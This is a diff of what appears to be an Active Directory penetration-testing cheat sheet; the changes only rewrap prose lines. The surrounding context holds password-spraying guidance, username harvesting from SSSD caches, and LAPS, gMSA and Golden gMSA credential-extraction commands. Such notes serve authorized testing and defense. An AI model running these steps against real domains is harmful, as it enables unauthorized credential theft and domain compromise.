@@ -168,7 +168,8 @@ rpcclient -U "" -N <dc_ip> -c "getdompwinfo"
 ldapsearch -h <dc_ip> -x -b "DC=domain,DC=local" -s sub "*" | grep -m 1 -B 10 pwdHistoryLength
 ```
 
-Rule: if LockoutBadCount = 5, spray maximum 3 passwords and wait LockoutDuration before next batch.
+Rule: if LockoutBadCount = 5, spray maximum 3 passwords and wait LockoutDuration
+before next batch.
 
 ---
 
@@ -193,7 +194,8 @@ dig SRV _kerberos._tcp.<domain> @<dns_server>
 
 ## Domain user/group enumeration from a domain-joined *nix host (no LDAP credentials)
 
-Entry point A: shell on a domain-joined Linux host, no domain credential yet. Bootstrap valid usernames before Kerberoasting/AS-REP/spray.
+Entry point A: shell on a domain-joined Linux host, no domain credential yet.
+Bootstrap valid usernames before Kerberoasting/AS-REP/spray.
 
 ```bash
 # Confirm domain-joined status and realm name
@@ -209,7 +211,8 @@ getent passwd <domain_username>
 id <domain_username>
 ```
 
-Root on the domain-joined host — read the SSSD cache directly, still no domain credential required:
+Root on the domain-joined host — read the SSSD cache directly, still no domain
+credential required:
 
 ```bash
 # LDB cache (modern SSSD) — list users
@@ -226,7 +229,8 @@ tdbdump cache_<realm_domain_name>.tdb | grep -iE '(ou|cn)=.*(user|group).*'
 getent group 'Domain Admins@<realm_domain_name>'
 ```
 
-Feed the resulting username list into AS-REP roasting or a lockout-aware spray — check `Password policy before spraying` above first.
+Feed the resulting username list into AS-REP roasting or a lockout-aware spray —
+check `Password policy before spraying` above first.
 
 ---
 
@@ -325,7 +329,9 @@ REG QUERY HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\
 
 ## LAPS password extraction
 
-LAPS (Local Administrator Password Solution) stores unique local admin passwords in AD. If you have `ReadLAPSPassword` rights (or `GenericAll`/`AllExtendedRights` on computer objects), you can read them.
+LAPS (Local Administrator Password Solution) stores unique local admin passwords
+in AD. If you have `ReadLAPSPassword` rights (or
+`GenericAll`/`AllExtendedRights` on computer objects), you can read them.
 
 ```bash
 # Enumerate LAPS with nxc/crackmapexec (from Linux)
@@ -365,7 +371,8 @@ RETURN n.name, c.name
 
 ## gMSA password extraction
 
-Group Managed Service Accounts (gMSA) have auto-rotated passwords. If you have `ReadGMSAPassword` rights on the gMSA, you can extract the NT hash.
+Group Managed Service Accounts (gMSA) have auto-rotated passwords. If you have
+`ReadGMSAPassword` rights on the gMSA, you can extract the NT hash.
 
 ```bash
 # gMSADumper (Python — from Linux)
@@ -388,7 +395,8 @@ bloodyAD --host <dc_ip> -d domain.local -u user -p pass get object 'svc_gmsa$' -
 
 ### Golden gMSA attack
 
-If you have compromised a domain and can read KDS root key attributes, you can compute gMSA passwords offline without touching AD again.
+If you have compromised a domain and can read KDS root key attributes, you can
+compute gMSA passwords offline without touching AD again.
 
 ```bash
 # Extract KDS root key (requires DA or equivalent)
